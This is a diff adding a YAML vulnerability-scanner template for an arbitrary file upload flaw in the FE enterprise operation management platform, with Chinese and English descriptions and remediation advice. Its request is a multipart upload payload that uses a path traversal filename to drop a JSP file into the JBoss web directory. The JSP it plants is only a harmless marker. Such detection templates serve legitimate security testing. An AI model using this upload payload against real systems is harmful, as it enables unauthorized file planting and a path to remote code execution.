@@ -1,0 +1,104 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0452
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /servlet/uploadAttachmentServlet
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryKNt0t4vBe8cX9rZk'
+    PostData: |-
+      ------WebKitFormBoundaryKNt0t4vBe8cX9rZk
+      Content-Disposition: form-data; name="uploadFile"; filename="../../../../../jboss/web/fe.war/123123.jsp"
+      Content-Type: text/plain
+
+      <% out.println("123123");%>
+      ------WebKitFormBoundaryKNt0t4vBe8cX9rZk
+      Content-Disposition: form-data; name="json"
+
+      {"iq":{"query":{"UpdateType":"mail"}}}
+      ------WebKitFormBoundaryKNt0t4vBe8cX9rZk--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: ../../../../../jboss/web/fe.war/123123.jsp
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 飞企互联-FE企业运营管理平台uploadAttachmentServlet存在任意文件上传漏洞
+    Description: |-
+      ```
+      app="FE-协作平台"
+      ```
+
+      访问`/servlet/uploadAttachmentServlet` 出现下面情况说明存在漏洞
+
+      ![image](https://github.com/wy876/POC/assets/139549762/f6e18f0b-09de-44bc-a9ca-440d92786ee7)
+      上传请求里带的文件名是 `../../../../../jboss/web/fe.war/123123.jsp`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="FE-协作平台"
+  en:
+    Name: Arbitrary File Upload Vulnerability in uploadAttachmentServlet of Feiqi Interconnection FE Enterprise Operation Management Platform
+    Description: |-
+      ```
+      app="FE-协作平台"
+      ```
+
+      Visiting `/servlet/uploadAttachmentServlet` and seeing the situation below indicates the vulnerability exists
+
+      ![image](https://github.com/wy876/POC/assets/139549762/f6e18f0b-09de-44bc-a9ca-440d92786ee7)
+      The file name carried in the upload request is `../../../../../jboss/web/fe.war/123123.jsp`, **and** the request returns a success status and the response body echoes that file name → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires additionally visiting the uploaded path (step two), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (form echo page), it will cause a false positive, please review manually.
+    Solution: Upload endpoints must require authentication and perform dual validation of extension whitelist plus Content-Type; rename uploaded files (do not keep the user-supplied file name) and store them outside the web root; disable script parsing in upload directories (e.g. an Nginx `location ^~ /uploads { }` block that does not forward requests to PHP).
+    AffectedProducts: 'Fingerprint: app="FE-协作平台"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://mp.weixin.qq.com/s/vRiYsWXKr0R0SKwx_aNYRQ
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
